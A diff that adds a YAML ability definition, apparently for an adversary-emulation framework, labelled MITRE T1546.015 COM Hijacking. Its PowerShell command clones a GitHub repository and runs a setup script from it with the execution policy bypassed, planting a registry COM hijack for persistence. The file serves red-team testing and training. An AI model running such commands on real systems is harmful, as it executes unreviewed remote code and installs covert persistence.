@@ -1,0 +1,16 @@
+id: t1546-015-com-hijacking
+name: T1546.015 COM Hijacking Setup
+description: Plants HKCU COM CLSID hijack entry for T1546.015 persistence
+tactic: persistence
+technique_id: T1546
+technique_name: Event Triggered Execution
+sub_technique: "COM Hijacking"
+tag: "mitre"
+executors:
+  - name: psh
+    platform: windows
+    command: |
+      if (-not (Test-Path "C:\Temp\PE-challenges")) { git clone https://github.com/hacktifytechnologies/Persistence "C:\Temp\PE-challenges" } else { git -C "C:\Temp\PE-challenges" pull --quiet }
+      powershell -ExecutionPolicy Bypass -File "C:\Temp\PE-challenges\T1546.015-COM_Hijacking\setup.ps1"
+    payloads: []
+    parsers: []
